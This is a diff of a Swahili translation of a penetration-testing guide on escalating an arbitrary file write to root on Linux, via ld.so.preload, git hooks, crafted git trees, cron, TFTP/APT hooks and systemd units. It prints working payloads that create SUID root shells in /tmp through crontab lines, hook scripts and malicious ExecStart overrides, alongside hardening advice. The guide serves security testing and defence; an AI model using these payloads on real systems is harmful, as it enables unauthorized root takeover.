@@ -1,11 +1,11 @@
-# Uandishi wa Faili Holela kwa Root
+# <span class="translation-source-anchor" id="arbitrary-file-write-to-root"></span>Uandishi wa Faili Holela kwa Root
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ### /etc/ld.so.preload
 
-`/etc/ld.so.preload` ni orodha ya mfumo mzima ya shared objects ambazo dynamic linker hupakia kabla ya shared objects nyingine. Hali ya secure-execution huweka vizuizi vya ziada kwa upakiaji wa awali, kwa hivyo njia ya maktaba kama `/tmp/pe.so` si mbinu ya jumla kwa SUID binaries.\
-Ukiweza kuunda au kurekebisha faili hii, mchakato unaopakia faili hiyo utapakia maktaba iliyoorodheshwa kabla ya shared objects zake nyingine, na hivyo kuruhusu utekelezaji wa code katika muktadha wa mchakato huo.<sup>[[12]](#references)</sup>
+`/etc/ld.so.preload` ni orodha ya mfumo mzima ya vitu vya pamoja ambavyo kiunganishi chenye nguvu hupakia kabla ya vitu vingine vya pamoja. Hali ya utekelezaji salama huweka vikwazo vya ziada kwenye upakiaji wa awali, kwa hivyo njia ya maktaba kama `/tmp/pe.so` si mbinu ya jumla kwa jozi za SUID.\
+Ikiwa unaweza kuiunda au kuirekebisha, mchakato unaopakia faili hiyo utapakia maktaba iliyoorodheshwa kabla ya vitu vingine vya pamoja, na kuruhusu utekelezaji wa msimbo katika muktadha wa mchakato huo.<sup>[[12]](#references)</sup>
 
 Kwa mfano: `echo "/tmp/pe.so" > /etc/ld.so.preload`
 
@@ -25,28 +25,28 @@ void _init() {
 //gcc -fPIC -shared -o pe.so pe.c -nostartfiles
 ```
 
-### OCR output kama constrained file-write
+### <span class="translation-source-anchor" id="ocr-output-as-a-constrained-file-write"></span>Matokeo ya OCR kama uandishi wa faili wenye vikwazo
 
-Huduma ya OCR inayomruhusu mpigaji kuchagua jina la faili litakalohifadhiwa inaweza kugeuza maandishi yaliyotambuliwa kwenye picha kuwa primitive ya **constrained file-write**. Baiti zinazohifadhiwa ni maandishi yaliyotambuliwa, si baiti za picha, kwa hiyo kagua matokeo ya OCR ili kuona kama yana makosa ya sintaksia. Ikiwa eneo lengwa linaloruhusiwa linaweza kutekeleza maudhui ya wavuti na linakubali jina la faili la `.php`, maandishi hayo yanaweza kutekelezwa yanapoombwa. Katika MakeSense, programu ya OCR iliyofikiwa kutoka ndani ilihifadhi maandishi chini ya `/saved/`; kisha seva yake ya PHP inayoendeshwa kama root ilitekeleza faili iliyohifadhiwa kama root. Uandishi ulizuiliwa kwenye saraka hiyo, na hakuna path traversal iliyoonyeshwa.<sup>[[37]](#references)</sup>
+Huduma ya OCR inayomruhusu mpigaji simu kuchagua jina la faili litakalohifadhiwa inaweza kubadilisha maandishi yanayotambuliwa kutoka kwenye picha kuwa uwezo wa **kuandika faili kwa vikwazo** . Baiti zilizohifadhiwa ni maandishi yaliyotambuliwa, si baiti za picha, kwa hivyo kagua matokeo ya OCR ili kuona kama yana makosa ya sintaksia. Ikiwa mahali panaporuhusiwa pa kuhifadhi faili hutekeleza msimbo wa wavuti na huruhusu jina la faili la `.php`, maandishi hayo yanaweza kutekelezwa yanapoombwa. Katika MakeSense, programu ya OCR iliyofikiwa ndani ya mtandao ilihifadhi maandishi chini ya `/saved/`; kisha seva yake ya PHP inayoendeshwa kama root ilitekeleza faili iliyohifadhiwa kama root. Uandishi ulizuiliwa kwenye saraka hiyo, bila kuonyesha uwezekano wa kupenya njia.<sup>[[37]](#references)</sup>
 
-Privilege inayopatikana wakati wa utekelezaji ni ya **mchakato unaotoa PHP**, si ya mwandishi wa OCR moja kwa moja. Thibitisha uelekezaji wa utekelezaji wa eneo lengwa na utambulisho wa runtime; mwandishi wa OCR anayeendeshwa kama root akiwa na seva ya wavuti isiyo na privilege hangemfanya PHP iendeshwe kama root.<sup>[[37]](#references)</sup> Linganisha na muundo wa moja kwa moja wa [kupakia kwenye web-root](../../pentesting-web/file-upload/).
+Haki unazopata wakati wa utekelezaji ni zile za **mchakato unaohudumia PHP**, si lazima zile za mwandishi wa OCR. Thibitisha ramani ya utekelezaji ya mahali faili inapoenda na utambulisho wa mtumiaji wa wakati wa utekelezaji; mwandishi wa OCR mwenye haki za root akiunganishwa na seva ya wavuti isiyo na haki za juu, haimaanishi kuwa PHP itaendeshwa kama root.<sup>[[37]](#references)</sup> Linganisha na [muundo wa upakiaji kwenye mzizi wa wavuti](../../pentesting-web/file-upload/) wa moja kwa moja.
 
 ### Git hooks
 
-**Git hooks** ni scripts zinazoweza kutekelezwa ambazo huendeshwa kutokana na matukio katika repository, yakiwemo shughuli za commit na merge. Ikiwa **script au mtumiaji mwenye privilege** ndiye anayetekeleza shughuli hizo na mshambuliaji anaweza **kuandika kwenye folda ya `.git`**, hook inaweza kutumiwa kwa **privilege escalation**.<sup>[[13]](#references)</sup>
+**Git hooks** ni hati zinazotekelezeka zinazoendeshwa kutokana na matukio katika hazina, ikiwemo shughuli za commit na merge. Ikiwa **hati au mtumiaji mwenye haki za juu** anatekeleza shughuli hizo na mshambuliaji anaweza **kuandika kwenye folda ya `.git`**, hook inaweza kutumiwa kwa **kupandisha haki**.<sup>[[13]](#references)</sup>
 
-Kwa mfano, inawezekana **kutengeneza script** katika git repo ndani ya **`.git/hooks`** ili iweze kutekelezwa kila mara commit mpya inapoundwa:
+Kwa mfano, inawezekana **kutengeneza hati** katika hazina ya git ndani ya **`.git/hooks`** ili iendeshwe kila mara commit mpya inapoundwa:
 
 ```bash
 echo -e '#!/bin/bash\n\ncp /bin/bash /tmp/0xdf\nchown root:root /tmp/0xdf\nchmod 4777 /tmp/0xdf' > pre-commit
 chmod +x pre-commit
 ```
 
-### Privileged Git tree export path traversal
+### <span class="translation-source-anchor" id="privileged-git-tree-export-path-traversal"></span>Kupenya njia katika uhamishaji wa mti wa Git wenye haki za juu
 
-Synchronizer yenye privileged inaweza kuepuka checkout na badala yake kuorodhesha repository inayoathiriwa na mshambuliaji kwa kutumia `git ls-tree`, kusoma kila blob kwa `git cat-file`, kuunganisha pathname iliyoripotiwa na staging directory, kisha kuiandika yenyewe. Hii huwa **arbitrary file write yenye privileges za synchronizer** inapounganisha `-c safe.directory=*` (inayozima ulinzi wa Git dhidi ya repository inayomilikiwa na mtumiaji tofauti) na kutokagua kama destination iko ndani ya directory inayoruhusiwa. Jina la tree-entry lililo absolute husababisha Python's `os.path.join(stage, name)` kupuuza `stage`; jina relative lenye `../` hutoroka nje wakati filesystem inapolitatua. Kwa kuwa application hutengeneza tree ghafi badala ya kuagiza Git ifanye checkout, ukataliwaji wa pathname wakati wa checkout haulindi sink.<sup>[[30]](#references)[[32]](#references)[[33]](#references)</sup>
+Kisawazishaji chenye haki za juu kinaweza kuepuka checkout na badala yake kuorodhesha hazina inayoathiriwa na mshambuliaji kwa kutumia `git ls-tree`, kusoma kila blob kwa `git cat-file`, kuunganisha jina la njia lililoripotiwa na saraka ya staging, na kuandika faili chenyewe. Hili huwa **uandishi wa faili holela kwa kutumia haki za kisawazishaji** linapounganisha `-c safe.directory=*` (kuzima ulinzi wa Git dhidi ya hazina inayomilikiwa na mtumiaji tofauti) na kutokuwepo kwa ukaguzi wa kuhakikisha lengwa lipo ndani ya eneo lililoruhusiwa. Jina kamili la kipengee cha mti husababisha `os.path.join(stage, name)` ya Python kutupilia mbali `stage`; jina la njia linganishi lenye `../` hupenya nje ya eneo linalolengwa mfumo wa faili unapolitatua. Kwa kuwa programu huunda faili za mti ghafi badala ya kuiomba Git ifanye checkout, kukataliwa kwa majina ya njia wakati wa checkout hakulindi lengwa.<sup>[[30]](#references)[[32]](#references)[[33]](#references)</sup>
 
-Tafuta umbo hili la code kwenye root services, timers, deployment agents, template importers, na backup/restore jobs:<sup>[[30]](#references)</sup>
+Tafuta muundo huu wa msimbo katika huduma zinazoendeshwa kama root, vipima muda, mawakala wa uwekaji, waingizaji wa violezo na kazi za kuhifadhi nakala/kurejesha:<sup>[[30]](#references)</sup>
 
 ```python
 entries = git("-c", "safe.directory=*", "ls-tree", "-rz", "HEAD")
@@ -57,7 +57,7 @@ for mode, oid, git_path in parse(entries):
         output.write(git("cat-file", "blob", oid))
 ```
 
-Ingizo la tree husimbikwa kama `<mode> SP <name> NUL <raw object ID>`. Chaguo la `git hash-object --literally` huruhusu kimakusudi data ya object ambayo uchanganuzi wa kawaida au `git fsck` inaweza kukataa, kwa hivyo clone ya muda inaweza kuunda tree ambayo jina lake la faili ni lengwa kamili la absolute. Mfano huu huunda blob ya faili ya cron, huifunga tree iliyoundwa kwa hila ndani ya commit, na kuhamisha branch kuielekeza; hata hivyo, kutumia mbinu hii kunahitaji ruhusa ya kusasisha repository inayotumiwa na kazi ya mtumiaji mwenye haki za juu na seva ya Git inayokubali object iliyoharibika.<sup>[[30]](#references)[[31]](#references)</sup>
+Kipengee cha mti husimbwa kama `<mode> SP <name> NUL <raw object ID>`. Chaguo la `git hash-object --literally` huruhusu kimakusudi data ya kitu ambayo uchanganuzi wa kawaida au `git fsck` huenda ikakataa, kwa hiyo nakala ya muda inaweza kuunda mti ambao jina la faili lake ni lengwa kamili. Mfano huu huunda blob ya faili ya cron, hufunga mti uliotengenezwa ndani ya commit, na kuelekeza branch kwake; unyonyaji bado unahitaji ruhusa ya kusasisha hifadhi inayotumiwa na kazi yenye upendeleo na seva ya Git inayokubali kitu kilichoharibika.<sup>[[30]](#references)[[31]](#references)</sup>
 
 ```bash
 blob=$(printf '%s\n' '* * * * * root cp /bin/bash /tmp/rootbash && chmod 6755 /tmp/rootbash' | git hash-object -w --stdin)
@@ -69,34 +69,34 @@ git ls-tree -r main
 git push --force origin main
 ```
 
-Hardening lazima ihusishe uingizaji wa repository na operesheni ya mwisho ya filesystem:<sup>[[30]](#references)[[33]](#references)[[34]](#references)</sup>
+Uimarishaji lazima ushughulikie uingizaji wa hifadhi na operesheni ya mwisho ya mfumo wa faili:<sup>[[30]](#references)[[33]](#references)[[34]](#references)</sup>
 
-- Badilisha `safe.directory=*` na repository mahususi ambazo service inapaswa kuamini, na inapowezekana, endesha uchakataji wa repository bila ruhusa za root.
-- Kataa majina ya absolute na sehemu yoyote ya `.` au `..` kabla ya kutengeneza faili. Baada ya kuunganisha njia, fanya canonicalization na uthibitishe kuwa lengwa limesalia ndani ya root iliyokusudiwa.
-- Epuka mashindano ya symlink ya check-then-open: fungua ukitumia file descriptor ya directory inayoaminika na, kwenye Linux, tumia `openat2()` pamoja na `RESOLVE_BENEATH` na `RESOLVE_NO_SYMLINKS` kwa njia zinazodhibitiwa na mshambuliaji.
-- Pendelea checkout ya kawaida kwenye directory iliyotengwa badala ya kutekeleza upya checkout kutoka kwenye matokeo ya plumbing. Ikiwa uingizaji wa raw-object unahitajika, wezesha uthibitishaji wa upande wa receive kama `receive.fsckObjects=true`; usipunguze ukali wa matokeo ya `receive.fsck.*` yanayohusu majina ya njia na yanayohitajika kukataa miti iliyoundwa kwa hila.
+- Badilisha `safe.directory=*` na hifadhi mahususi ambazo huduma lazima iziamini, na inapowezekana, tekeleza uchakataji wa hifadhi bila haki za root.
+- Kataa majina kamili na kipengele chochote cha `.` au `..` kabla ya kuweka nyenzo. Baada ya kuunganisha njia, ibadilishe kuwa ya kanoni na uthibitishe kuwa lengwa linabaki ndani ya mzizi uliokusudiwa.
+- Epuka mashindano ya kiungo cha mfano ya kuangalia-kisha-kufungua: fungua ukilinganisha na kielezi cha saraka kinachoaminika na, kwenye Linux, tumia `openat2()` pamoja na `RESOLVE_BENEATH` na `RESOLVE_NO_SYMLINKS` kwa njia zinazodhibitiwa na mshambulizi.
+- Pendelea checkout ya kawaida katika saraka iliyotengwa badala ya kutekeleza upya checkout kutoka matokeo ya plumbing. Ikiwa uingizaji wa object ghafi unahitajika, washa uthibitishaji wa upande wa receive kama vile `receive.fsckObjects=true`; usipunguze ukali wa matokeo ya `receive.fsck.*` yanayohusiana na majina ya njia na yanayohitajika kukataa miti iliyotengenezwa.
 
-### Usambazaji wa usanidi wenye ruhusa za juu
+### <span class="translation-source-anchor" id="privileged-configuration-deployment"></span>Usambazaji wa usanidi wenye upendeleo
 
-Baadhi ya service za usimamizi huhifadhi hali ya mfumo inayokusudiwa kwenye faili ya usanidi na baadaye huisambaza kwa kutumia ruhusa za juu. Kwa mfano, [openmediavault huhifadhi usanidi kwenye `/etc/openmediavault/config.xml`](https://docs.openmediavault.org/en/7.x/faq.html), na [interface yake ya RPC](https://docs.openmediavault.org/en/8.x/development/tools/omv_rpc.html) inaweza kutumia mabadiliko ya service. Ikiwa akaunti yenye ruhusa za chini inaweza kuandika au kubadilisha faili hiyo, chunguza ikiwa inaweza pia kuomba usambazaji ulioidhinishwa na kama module iliyochaguliwa hutumia sehemu iliyobadilishwa kama root. Funguo za akaunti za SSH, amri zilizopangwa, na usakinishaji wa package zina masharti tofauti; kuwepo kwa faili tu au faili ya XML inayoweza kuandikwa hakuthibitishi kuwa mojawapo inawezekana. Kagua ruhusa za faili na parent, groups za mtumiaji anayeomba na ruhusa zake za RPC, toleo lililosakinishwa, na sehemu halisi inayotumia usanidi, bila kuhariri usanidi au kuendesha operesheni ya apply wakati wa uchunguzi.
+Baadhi ya huduma za usimamizi huhifadhi hali ya mfumo inayokusudiwa katika faili ya usanidi na baadaye huisambaza kwa kutumia haki zilizoinuliwa. Kwa mfano, [openmediavault huhifadhi usanidi katika `/etc/openmediavault/config.xml`](https://docs.openmediavault.org/en/7.x/faq.html), na [kiolesura chake cha RPC](https://docs.openmediavault.org/en/8.x/development/tools/omv_rpc.html) kinaweza kutumia mabadiliko ya huduma. Ikiwa akaunti yenye haki za chini inaweza kuandika au kubadilisha faili hiyo, chunguza ikiwa inaweza pia kuomba usambazaji ulioidhinishwa na ikiwa moduli iliyochaguliwa hutumia uga uliobadilishwa kama root. Funguo za akaunti za SSH, amri zilizopangwa, na usakinishaji wa vifurushi zina masharti tofauti; kuwepo tu kwa faili au faili ya XML inayoweza kuandikwa hakuthibitishi lolote kati ya hayo. Kagua ruhusa za faili na saraka zake za mzazi, makundi ya mpigaji na idhini ya RPC, toleo lililosakinishwa, na mtumiaji halisi wa faili hiyo bila kuhariri usanidi au kuendesha operesheni ya kuitumia wakati wa ukaguzi.
 
-Ufafanuzi wa action za Fail2Ban chini ya `/etc/fail2ban/action.d/` ni mpaka mwingine wa usanidi wenye ruhusa za juu. Mtumiaji anayeweza kuandika na kutafuta kwenye directory hiyo anaweza kubadilisha ufafanuzi wa action au kuongeza override, lakini ruhusa za directory pekee hazithibitishi utekelezaji wa code. Thibitisha kuwa jail iliyowezeshwa huchagua action iliyoathiriwa, kuwa service ya Fail2Ban huiendesha kwa ruhusa za juu, na kuwa reload/restart iliyoidhinishwa pamoja na tukio la ban linalolingana vitatokea. Ruhusa isiyohusiana ya sudo ya kuanzisha upya Fail2Ban ina umuhimu tu inapohusu uendeshaji husika wa service na ufafanuzi uliobadilishwa unapakiwa. [Usanidi wa action wa Fail2Ban](https://github.com/fail2ban/fail2ban/blob/master/man/jail.conf.5) unaeleza uhusiano kati ya directory ya action na jail; [action yake ya mfano](https://github.com/fail2ban/fail2ban/blob/master/config/action.d/iptables.conf) inaonyesha kuwa `actionban` huendeshwa wakati wa ban kwa ruhusa za mtumiaji wa service. Kagua ruhusa na usanidi unaotumika bila kubadilisha action au kuchochea ban wakati wa uchunguzi.
+Ufafanuzi wa vitendo vya Fail2Ban chini ya `/etc/fail2ban/action.d/` ni mpaka mwingine wa usanidi wenye upendeleo. Mtumiaji anayeweza kuandika na kutafuta ndani ya saraka hiyo huenda akaweza kubadilisha ufafanuzi wa kitendo au kuongeza ubatilishaji, lakini ruhusa za saraka pekee hazithibitishi utekelezaji wa msimbo. Thibitisha kuwa jela iliyowashwa kweli huchagua kitendo kilichoathiriwa, kuwa huduma ya Fail2Ban hukitekeleza kwa haki za juu zaidi, na kuwa upakiaji upya/kuanzisha upya ulioidhinishwa pamoja na tukio linalolingana la kupiga marufuku litatokea. Ruhusa isiyohusiana ya sudo ya kuanzisha upya Fail2Ban inahusika tu inapotumika kwa mwito halisi wa huduma na ufafanuzi uliobadilishwa umepakiwa. [Usanidi wa vitendo vya Fail2Ban](https://github.com/fail2ban/fail2ban/blob/master/man/jail.conf.5) unaeleza uhusiano kati ya saraka ya vitendo na jela; [kitendo cha mfano](https://github.com/fail2ban/fail2ban/blob/master/config/action.d/iptables.conf) kinaonyesha kuwa `actionban` huendeshwa wakati wa marufuku kwa haki za mtumiaji wa huduma. Kagua ruhusa na usanidi unaotumika bila kubadilisha vitendo au kusababisha marufuku wakati wa ukaguzi.
 
-Kuna mpaka tofauti pale jail ya Fail2Ban iliyowezeshwa inapotumia action ya barua pepe inayoongezewa taarifa za WHOIS. [CVE-2021-32749](https://github.com/fail2ban/fail2ban/security/advisories/GHSA-m985-3f3v-cwmm) ilihusisha maandishi ya WHOIS yasiyoaminika yaliyopitishwa kwa GNU mailutils `mail`, ambayo uchakataji wake wa escape ungeweza kuendesha amri. Mwandishi wa faili mwenye ruhusa za chini anaweza kushawishi jibu ikiwa anaweza kubadilisha usanidi wa kubainisha server wa **client ya WHOIS iliyochaguliwa**; [faili ya `whois.conf(5)` ya Debian](https://manpages.debian.org/bookworm/whois/whois.conf.5.en.html) inaeleza faili moja ya aina hiyo, lakini njia na matumizi yake hutofautiana kulingana na usakinishaji. Kagua jail/action inayotumika, utambulisho wa service, client halisi ya WHOIS na njia ya usanidi, utekelezaji wa mail, uwezo wa kudhibiti jibu, na marekebisho ya vendor au backport iliyosakinishwa. Faili ya usanidi wa WHOIS inayoweza kuandikwa, toleo la Fail2Ban, au action ya mail pekee havithibitishi mnyororo huu; epuka kuuliza server ya nje au kuchochea ban wakati wa uchunguzi usiohusisha mabadiliko.
+Kuna mpaka tofauti wakati jela ya Fail2Ban iliyowashwa inatumia kitendo cha barua pepe kilichoboreshwa kwa WHOIS. [CVE-2021-32749](https://github.com/fail2ban/fail2ban/security/advisories/GHSA-m985-3f3v-cwmm) ilihusu maandishi ya WHOIS yasiyoaminika yaliyopitishwa kwa GNU mailutils `mail`, ambayo uchakataji wake wa herufi za escape ungeweza kuendesha amri. Mtumiaji mwenye haki za chini anayeweza kuandika faili huenda akaathiri jibu ikiwa anaweza kubadilisha usanidi wa kubatilisha seva wa **kiteja cha WHOIS kilichochaguliwa** ; [`whois.conf(5)` ya Debian](https://manpages.debian.org/bookworm/whois/whois.conf.5.en.html) inaeleza faili moja ya aina hiyo, lakini njia yake na matumizi yake hutofautiana kulingana na usakinishaji. Kagua jail/action inayotumika, utambulisho wa huduma, mteja halisi wa WHOIS na njia ya faili ya usanidi, utekelezaji wa barua pepe, udhibiti wa majibu, na marekebisho ya muuzaji au backport iliyosakinishwa. Faili ya usanidi ya WHOIS inayoweza kuandikwa, toleo la Fail2Ban, au kitendo cha barua pepe pekee havithibitishi mlolongo huu; epuka kuuliza seva ya nje au kusababisha marufuku wakati wa uchunguzi tulivu.
 
-### Uundaji wa faili wa TFTP na hooks za package zenye ruhusa za juu
+### <span class="translation-source-anchor" id="tftp-file-creation-and-privileged-package-hooks"></span>Uundaji wa faili za TFTP na mihimili ya vifurushi yenye ruhusa za juu
 
-Service ya TFTP inayofikika inaweza kuvuka mpaka wa container au mtumiaji wa ndani wakati mipangilio **inayotumika** ya tftpd-hpa huiendesha kama root, huweka root ya filesystem kama directory ya `--secure`, na kuwezesha `--create`. [Mwongozo wa tftpd-hpa](https://manpages.debian.org/trixie/tftpd-hpa/tftpd.8.en.html) unaeleza chaguo za uundaji na mtumiaji. Hii inaweza kutumika kuunda faili mpya kwenye directory ya usanidi yenye ruhusa za juu, ikiwemo `/etc/apt/apt.conf.d/`; huenda bado isiwezekane kubadilisha faili iliyopo. [Mwongozo wa usanidi wa APT](https://manpages.debian.org/bookworm/apt/apt.conf.5.en.html) unaeleza amri za `APT::Update::Pre-Invoke`. `apt update` inayoendeshwa na root inaweza kuwa mtumiaji mwenye ruhusa za juu **tu ikiwa** inasoma faili mpya ya usanidi. Thibitisha hoja na utambulisho halisi wa daemon inayoendesha, ufikikaji wa mtandao na uchujaji wake, sera ya uundaji wa directory lengwa, wigo wa usanidi unaotumika wa APT, na uendeshaji wa baadaye wenye ruhusa za juu. Faili ya chaguomsingi, directory lengwa inayoweza kuandikwa, au amri ya APT iliyopangwa peke yake havithibitishi njia nzima. Uchunguzi wa awali unapaswa kusoma tu usanidi na metadata za ndani zenye ukubwa wenye kikomo, bila kupakia faili au kuendesha APT.
+Huduma ya TFTP inayoweza kufikiwa inaweza kuvuka mpaka wa kontena au wa mtumiaji wa ndani wakati mipangilio yake **inayotumika** ya tftpd-hpa inaendeshwa kama root, inafichua mzizi wa mfumo wa faili kama saraka ya `--secure`, na kuwezesha `--create`. [Mwongozo wa tftpd-hpa](https://manpages.debian.org/trixie/tftpd-hpa/tftpd.8.en.html) unaeleza chaguo za uundaji na mtumiaji. Hili linaweza kuruhusu kuunda faili mpya katika saraka ya usanidi yenye ruhusa za juu, ikiwemo `/etc/apt/apt.conf.d/`; faili iliyopo bado inaweza kuzuia kubadilishwa. [Mwongozo wa usanidi wa APT](https://manpages.debian.org/bookworm/apt/apt.conf.5.en.html) unaeleza amri za `APT::Update::Pre-Invoke`. `apt update` inayoendeshwa kama root inaweza kuwa programu ya matumizi yenye ruhusa za juu **ikiwa tu** inasoma faili mpya ya usanidi. Thibitisha hoja na utambulisho halisi wa daemon inayoendeshwa, ufikikaji wa mtandao na uchujaji wake, sera ya uundaji wa saraka lengwa, wigo halisi wa usanidi wa APT, na mwito wa baadaye wenye ruhusa za juu. Faili chaguomsingi, saraka lengwa inayoweza kuandikwa, au amri ya APT iliyoratibiwa pekee havithibitishi njia nzima. Uchunguzi tulivu unapaswa kusoma usanidi na metadata za ndani zilizowekewa mipaka pekee, bila kupakia faili au kuendesha APT.
 
-### Cron na faili za muda
+### <span class="translation-source-anchor" id="cron--time-files"></span>Faili za Cron na Muda
 
-Ikiwa unaweza **kuandika faili zinazohusiana na cron ambazo root huendesha**, kwa kawaida unaweza kupata utekelezaji wa code mara nyingine kazi hiyo itakapoendeshwa. Malengo yanayovutia ni pamoja na:<sup>[[14]](#references)[[20]](#references)</sup>
+Ikiwa unaweza **kuandika faili zinazohusiana na cron ambazo root huendesha**, kwa kawaida unaweza kutekeleza msimbo wakati kazi hiyo itakapoendeshwa tena. Malengo yanayoweza kuvutia ni pamoja na:<sup>[[14]](#references)[[20]](#references)</sup>
 
 - `/etc/crontab`
 - `/etc/cron.d/*`
 - `/etc/cron.hourly/*`, `/etc/cron.daily/*`, `/etc/cron.weekly/*`, `/etc/cron.monthly/*`
-- Crontab ya root yenyewe kwenye `/var/spool/cron/` au `/var/spool/cron/crontabs/`
-- Timers za `systemd` na service zinazoanzishwa nazo
+- Crontab yenyewe ya root katika `/var/spool/cron/` au `/var/spool/cron/crontabs/`
+- Vipima muda vya `systemd` na huduma zinazoanzishwa navyo
 
 Ukaguzi wa haraka:
 
@@ -107,19 +107,19 @@ systemctl list-timers --all 2>/dev/null
 grep -R "run-parts\\|cron" /etc/crontab /etc/cron.* /etc/cron.d 2>/dev/null
 ```
 
-Njia za kawaida za matumizi mabaya:
+Njia za kawaida za kutumia vibaya:
 
 - **Ongeza kazi mpya ya cron ya root** kwenye `/etc/crontab` au faili katika `/etc/cron.d/`
-- **Badilisha script** ambayo tayari inaendeshwa na `run-parts`
-- **Backdoor target ya timer iliyopo** kwa kurekebisha script au binary inayoizindua
+- **Badilisha hati** ambayo tayari inaendeshwa na `run-parts`
+- **Weka mlango wa nyuma kwenye lengo la kipima muda kilichopo** kwa kurekebisha hati au programu inayozinduliwa nacho
 
-Mfano wa payload ndogo ya cron:
+Mfano mdogo wa mzigo wa cron:
 
 ```bash
 echo '* * * * * root cp /bin/bash /tmp/rootbash && chown root:root /tmp/rootbash && chmod 4777 /tmp/rootbash' >> /etc/crontab
 ```
 
-Ikiwa unaweza tu kuandika ndani ya saraka ya cron inayotumiwa na `run-parts`, weka faili inayoweza kutekelezwa humo badala yake:
+Ikiwa unaweza kuandika tu ndani ya saraka ya cron inayotumiwa na `run-parts`, weka faili inayoweza kutekelezwa humo badala yake:
 
 ```bash
 cat > /etc/cron.daily/backup <<'EOF'
@@ -131,24 +131,24 @@ EOF
 chmod +x /etc/cron.daily/backup
 ```
 
-Vidokezo:
+Notes:
 
-- `run-parts` kwa kawaida hupuuza majina ya faili yenye nukta, kwa hiyo pendelea majina kama `backup` badala ya `backup.sh`.<sup>[[15]](#references)</sup>
-- Baadhi ya mifumo hutumia timers za `systemd` badala ya cron ya kawaida, lakini wazo la kuzitumia vibaya ni lilelile: **rekebisha kile ambacho root itatekeleza baadaye**.<sup>[[20]](#references)</sup>
+- Kwa kawaida `run-parts` hupuuza majina ya faili yenye nukta, kwa hiyo pendelea majina kama `backup` badala ya `backup.sh`.<sup>[[15]](#references)</sup>
+- Baadhi ya mifumo hutumia vipima muda vya `systemd` badala ya cron ya kawaida, lakini wazo la matumizi mabaya ni lilelile: **rekebisha kitakachoendeshwa na root baadaye**.<sup>[[20]](#references)</sup>
 
-### Faili za Service na Socket
+### <span class="translation-source-anchor" id="service--socket-files"></span>Faili za Service na Socket
 
-Ikiwa unaweza kuandika **faili za unit za `systemd`** au faili zinazorejelewa nazo, unaweza kupata code execution kama root kwa kupakia upya na kuwasha upya unit, au kwa kusubiri njia ya uanzishaji wa service/socket ianzishe.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)</sup>
+Ukiweza kuandika **`systemd` unit files** au faili zinazorejelewa nazo, unaweza kupata uwezo wa kutekeleza msimbo kama root kwa kupakia upya na kuwasha upya unit hiyo, au kwa kusubiri njia ya uanzishaji wa service/socket ianzishe.<sup>[[16]](#references)[[17]](#references)[[18]](#references)[[19]](#references)</sup>
 
-Pia kagua ruhusa za kuandika na kutafuta kwenye saraka yenyewe ya system unit, pamoja na ACLs: mtumiaji anaweza kuunda unit mpya ndani ya `/etc/systemd/system` hata kama haruhusiwi kusoma au kuorodhesha saraka hiyo. Njia hiyo pekee haiwashi chochote. Thibitisha kuwa system manager itapakia unit mpya, kwamba anayeita ana ruhusa halali ya `systemctl start` au `restart` yenye uwezo wa root kwa jina lake (au njia nyingine ya uanzishaji yenye upendeleo), na kwamba service inaendeshwa kwa utambulisho uliokusudiwa. Unit iliyopo na iliyopakiwa ambayo imebadilishwa kwenye diski inaweza kuhitaji `daemon-reload`; unit yenye jina jipya ina tabia tofauti ya upakiaji. Kagua hoja na vizuizi kamili vya sudo kabla ya kuamua kuwa kanuni ya restart yenye wildcard inatosha. Tazama [njia ya utafutaji ya unit za systemd](https://www.freedesktop.org/software/systemd/man/latest/systemd.unit.html) na [semantiki za upakiaji na reload za systemctl](https://www.freedesktop.org/software/systemd/man/latest/systemctl.html).
+Pia angalia ruhusa za kuandika na kutafuta kwenye saraka yenyewe ya system unit, ikijumuisha ACL: mtumiaji anaweza kuunda unit mpya katika `/etc/systemd/system` hata kama amezuiwa kusoma au kuorodhesha saraka. Njia hiyo pekee haianzishi chochote. Thibitisha kuwa meneja wa mfumo atapakia unit mpya, kwamba mtumiaji anayeianzisha ana ruhusa yenye uwezo wa root ya `systemctl start` au `restart` kwa jina lake (au njia nyingine ya uanzishaji yenye upendeleo), na kwamba service inaendeshwa kwa utambulisho uliokusudiwa. Unit iliyopo na iliyopakiwa ambayo imebadilishwa kwenye diski inaweza kuhitaji `daemon-reload`; unit yenye jina jipya hupakiwa kwa namna tofauti. Kagua hoja na vizuizi halisi vya sudo kabla ya kudhani kuwa kanuni ya kuanzisha upya yenye wildcard inatosha. Tazama [njia ya utafutaji ya systemd unit](https://www.freedesktop.org/software/systemd/man/latest/systemd.unit.html) na [semantiki za kupakia na kupakia upya za systemctl](https://www.freedesktop.org/software/systemd/man/latest/systemctl.html).
 
 Malengo yanayovutia ni pamoja na:
 
 - `/etc/systemd/system/*.service`
 - `/etc/systemd/system/*.socket`
 - Mabadiliko ya ziada katika `/etc/systemd/system/<unit>.d/*.conf`
-- Script/binari za service zinazorejelewa na `ExecStart=`, `ExecStartPre=`, `ExecStartPost=`
-- Njia za `EnvironmentFile=` zinazoweza kuandikwa na kupakiwa na service ya root
+- Skripti/jozi za service zinazorejelewa na `ExecStart=`, `ExecStartPre=`, `ExecStartPost=`
+- Njia za `EnvironmentFile=` zinazoweza kuandikwa na kupakiwa na service inayoendeshwa kama root
 
 Ukaguzi wa haraka:
 
@@ -161,12 +161,12 @@ grep -R "^ExecStart=\\|^EnvironmentFile=\\|^ListenStream=" /etc/systemd/system /
 
 Njia za kawaida za matumizi mabaya:
 
-- **Overwrite `ExecStart=`** katika service unit inayomilikiwa na root ambayo unaweza kuhariri
-- **Add a drop-in override** yenye `ExecStart=` hasidi na kwanza uondoe ile ya zamani
-- **Backdoor** script/binary ambayo tayari imerejelewa na unit
-- **Hijack a socket-activated service** kwa kuhariri faili ya `.service` inayolingana, ambayo huanza socket inapopokea muunganisho
+- **Andika juu ya `ExecStart=`** katika faili ya unit ya service inayomilikiwa na root ambayo unaweza kurekebisha
+- **Ongeza mabadiliko ya ziada** yenye `ExecStart=` hasidi na ufute ya zamani kwanza
+- **Weka mlango wa nyuma kwenye skripti/jozi** ambayo unit tayari inairejelea
+- **Tekeleza utekaji wa service inayoamilishwa na socket** kwa kurekebisha faili inayolingana ya `.service`, ambayo huanzishwa socket inapopokea muunganisho
 
-Mfano wa override hasidi:
+Mfano wa mabadiliko hasidi:
 
 ```ini
 [Service]
@@ -182,13 +182,13 @@ systemctl restart vulnerable.service
 # or trigger the socket-backed service by connecting to it
 ```
 
